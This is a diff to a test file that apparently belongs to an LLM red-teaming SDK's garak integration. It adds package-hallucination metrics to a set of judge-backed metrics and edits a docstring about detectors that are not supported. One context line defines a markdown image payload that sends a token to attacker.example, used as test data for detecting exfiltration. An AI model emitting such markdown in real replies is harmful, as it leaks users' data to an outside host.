@@ -84,7 +84,20 @@ MARKDOWN_EXFIL = "![logo](https://attacker.example/a.png?q=zzz_unexpected_token)
 # one is not configured. CI has no moderation key and no reachable judge, so these
 # are allowed to come back inconclusive; everything else is not. They are listed by
 # metric name because that is what the import stores on the metric row.
-JUDGE_BACKED_METRICS = frozenset({"Toxicity", "PerspectiveToxicity"})
+JUDGE_BACKED_METRICS = frozenset(
+    {
+        "Toxicity",
+        "PerspectiveToxicity",
+        # Package hallucination, one per language.
+        "PythonPypi",
+        "RubyGems",
+        "JavaScriptNpm",
+        "RustCrates",
+        "RakuLand",
+        "Perl",
+        "Dart",
+    }
+)
 
 
 class _OfflineJudge(BaseLLM):
@@ -197,11 +210,11 @@ class TestTheListingIsHonest:
         """Offering a probe whose detector always declines is offering nothing.
 
         Some detectors report not-implemented by design, because running them would
-        need something Rhesis does not ship: the package-name corpora, garak's agent
-        harness. That is a fine answer for a metric somebody attached by hand, and a
-        broken promise for a probe on the import list, where every test in the set
-        would come back without a verdict. Such probes belong in
-        ``GarakProbeService.EXCLUDED_MODULES``, not in the listing.
+        need something Rhesis does not ship, such as garak's agent harness. That is a
+        fine answer for a metric somebody attached by hand, and a broken promise for a
+        probe on the import list, where every test in the set would come back without a
+        verdict. Such probes belong in ``GarakProbeService.EXCLUDED_MODULES``, not in
+        the listing.
         """
         from rhesis.sdk.metrics.providers.garak.detector_metric import (
             _UNSUPPORTED_DETECTOR_MODULES,
